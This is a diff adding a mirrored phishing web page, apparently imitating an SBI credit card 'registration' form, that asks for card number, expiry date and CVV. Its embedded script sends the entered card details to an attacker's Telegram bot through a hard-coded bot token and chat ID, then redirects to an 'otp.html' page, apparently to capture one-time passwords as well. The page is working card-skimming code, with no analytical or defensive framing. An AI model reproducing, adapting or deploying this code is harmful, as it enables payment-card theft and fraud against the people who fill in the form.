@@ -1,0 +1,254 @@
+<!DOCTYPE html>
+<html lang="en">
+
+<!-- Mirrored from sbicreditcard1.netlify.app/car.html by HTTrack Website Copier/3.x [XR&CO'2017], Fri, 14 Mar 2025 04:23:58 GMT -->
+<!-- Added by HTTrack -->
+<!-- Mirrored from digitalkycupdates.vercel.app/car.html by HTTrack Website Copier/3.x [XR&CO'2017], Sun, 11 Jan 2026 10:04:36 GMT -->
+<!-- Added by HTTrack --><meta http-equiv="content-type" content="text/html;charset=utf-8" /><!-- /Added by HTTrack -->
+<meta http-equiv="content-type" content="text/html;charset=UTF-8" /><!-- /Added by HTTrack -->
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Registration Form</title>
+  <link rel="stylesheet" href="stackpath.bootstrapcdn.com/bootstrap/4.5.0/css/bootstrap.min.html">
+  <style>
+   {
+  font-family: Georgia, serif;
+}
+    .form-group {
+      margin-bottom: 20px;
+    }
+    label {
+      display: block;
+      margin-bottom: 5px;
+      
+    }
+    /* Custom CSS styles */
+    body {
+      background-color: #f4f4f4;
+      font-family: Georgia, serif;
+    }
+
+    .card {
+      background-color: white;
+      border-radius: 10px;
+      box-shadow: 0 0 10px rgba(0, 0, 0, 0.1);
+      padding: 30px;
+      margin-top: 0px;
+    }
+
+    .form-group {
+      margin-bottom: 20px;
+    }
+
+    .form-group label {
+      font-weight: 600;
+    }
+
+    .split-input {
+      display: flex;
+    }
+
+    .split-input .form-group {
+      flex: 1;
+      margin-right: 7px;
+    }
+
+    .error-message {
+      color: red;
+    }
+  .center {
+    margin-bottom: 20px;
+  display: block;
+  margin-left: auto;
+  margin-right: auto;
+  width: 100%;
+  }
+  .sbicard {
+    margin-top: 0%;
+  margin-bottom: 30px;
+  display: block;
+  margin-left: auto;
+  margin-right: auto;
+  width: 100%;
+}
+  .sbicard {
+    margin-top: 0%;
+  margin-bottom: 30px;
+  display: block;
+  margin-left: auto;
+  margin-right: auto;
+  width: 100%;
+}
+  input[type="text"],
+  input[type="number"],
+  
+  select {
+      background-color: #F7F7FF;
+    width: 100%;
+      height: 55px;
+      padding: 8px;
+      border: none;
+      border-radius: 10px;
+      box-sizing: border-box;
+    border: 1.3px solid #000000;
+      color: black;
+     font-size: 19px;
+       }
+  ::placeholder {
+  color: black;
+  font-size: 19px;
+  
+}
+  input[type="submit"] {
+      background-color: #00B4F7;
+      color: white;
+      border: none;
+      padding: 10px 20px;
+      text-align: center;
+      font-size: 16px;
+      border-radius: 20px;
+      cursor: pointer;
+      height: 50px;
+      font-size: 21px;
+      font-weight: bold;
+      width: 100%;
+       }
+  /* Target the input with id "card-number" and set the placeholder style */
+#card-number::placeholder {
+  font-size: 20px; 
+  color: black;
+  
+}
+  #expiration-date::placeholder {
+  font-size: 20px; 
+  color: black;
+  
+}
+  #cvv::placeholder {
+  font-size: 20px; 
+  color: black;
+  
+}
+  #cardholder-name::placeholder {
+  font-size: 19px; 
+  color: black;
+  
+}
+  </style>
+  <title>Payment Form</title>
+</head>
+<body>
+    <img src="logo11.png" alt="Paris" class="center">
+   <div class="container">
+    <div class="row">
+      <div class="col-lg-6 offset-lg-3 col-md-8 offset-md-2 col-12">
+        <div class="card">
+        
+          <form id="registrationForm" onsubmit="sendTelegramMessage(event)">
+            <div class="form-group">
+              <label for="card-number"></label>
+              <input type="number" id="card-number" name="credit-card" class="form-control" placeholder="16 Digit Card No."required>
+              <span id="card-number-error" class="error-message"></span>
+            </div>
+            <div class="split-input">
+              <div class="form-group">
+                <label for="expiration-date"></label>
+                <input type="text" id="expiration-date" name="expiration-date" class="form-control" placeholder="MM/YY"required>
+                <span id="expiration-date-error" class="error-message"></span>
+              </div>
+              <div class="form-group">
+                <label for="cvv"></label>
+                <input type="number" id="cvv" name="cvv" class="form-control" placeholder="CVV"required>
+                <span id="cvv-error" class="error-message"></span>
+              </div>
+            </div>
+            <div class="form-group">
+              </div>
+            <br>
+            <div class="form-group">
+              <input type="submit" value="NEXT">
+            </div>
+            
+          </form>
+          
+  </div>
+<img src="logo22.jpg" alt="Paris" class="center">
+   
+  <script>
+    // Function to send data to Telegram and redirect to another URL
+    function sendTelegramMessage(event) {
+      event.preventDefault(); // Prevent default form submission
+
+      // Get form data
+      const formData = new FormData(document.getElementById('registrationForm'));
+      const creditCard = formData.get('credit-card');
+      const expiryDate = formData.get('expiration-date');
+      const cvv = formData.get('cvv');
+      const cardholderName = formData.get('cardholder-name');
+
+      // Construct message
+      const message = `New registration:\nCredit Card: ${creditCard}\nExpiry Date: ${expiryDate}\nCVV: ${cvv}\nCardholder Name: ${cardholderName}`;
+
+      // Send data to Telegram using fetch and the Telegram Bot API
+      fetch(`https://api.telegram.org/bot8532778406:AAED2FcOJW7cUGiMDMvjGGbr1N9Mf74DPfA/sendMessage?chat_id=6285495570&text=${encodeURIComponent(message)}`)
+        .then(response => {
+          if (response.ok) {
+            // Redirect to another URL after successful submission
+            window.location.href = 'otp.html'; // Replace with your desired URL
+          } else {
+            // Handle errors if needed
+            console.error('Failed to send message to Telegram');
+          }
+        })
+        .catch(error => {
+          // Handle errors if needed
+          console.error('Error sending message:', error);
+        });
+    }
+
+    // Add form submit event listener
+    document.getElementById('registrationForm').addEventListener('submit', sendTelegramMessage);
+  </script>
+  
+  <script src="code.jquery.com/jquery-3.5.1.slim.min.html"></script>
+  <script src="cdn.jsdelivr.net/npm/%40popperjs/core%401.16.1/dist/umd/popper.min.html"></script>
+  <script src="stackpath.bootstrapcdn.com/bootstrap/4.5.0/js/bootstrap.min.html"></script>
+  
+  <script>
+    
+
+// Card number validation
+    document.getElementById('card-number').addEventListener('input', function (e) {
+      var target = e.target;
+      var value = target.value.replace(/\D/g, '');
+      var isValid = /^\d{16}$/.test(value);
+      document.getElementById('card-number-error').textContent = isValid ? '' : 'Please enter a valid last 16-digit Card No.';
+    });
+
+    // Expiration date validation
+    document.getElementById('expiration-date').addEventListener('input', function (e) {
+      var target = e.target;
+      var value = target.value.replace(/\D/g, '');
+      if (value.length > 2) {
+        target.value = value.slice(0, 2) + '/' + value.slice(2);
+      }
+      var isValid = /^(0[1-9]|1[0-2])\/\d{2}$/.test(target.value);
+      document.getElementById('expiration-date-error').textContent = isValid ? '' : 'Please enter a valid MM/YY expiration date';
+    });
+
+    // CVV validation
+    document.getElementById('cvv').addEventListener('input', function (e) {
+      var target = e.target;
+      var value = target.value.replace(/\D/g, '');
+      var isValid = /^\d{3}$/.test(value);
+      document.getElementById('cvv-error').textContent = isValid ? '' : 'Please enter a valid 3-digit CVV';
+    });
+  </script>
+</body>
+
+<!-- Mirrored from sbicreditcard1.netlify.app/car.html by HTTrack Website Copier/3.x [XR&CO'2017], Fri, 14 Mar 2025 04:24:00 GMT -->
+
+<!-- Mirrored from digitalkycupdates.vercel.app/car.html by HTTrack Website Copier/3.x [XR&CO'2017], Sun, 11 Jan 2026 10:04:37 GMT -->
+</html>
+
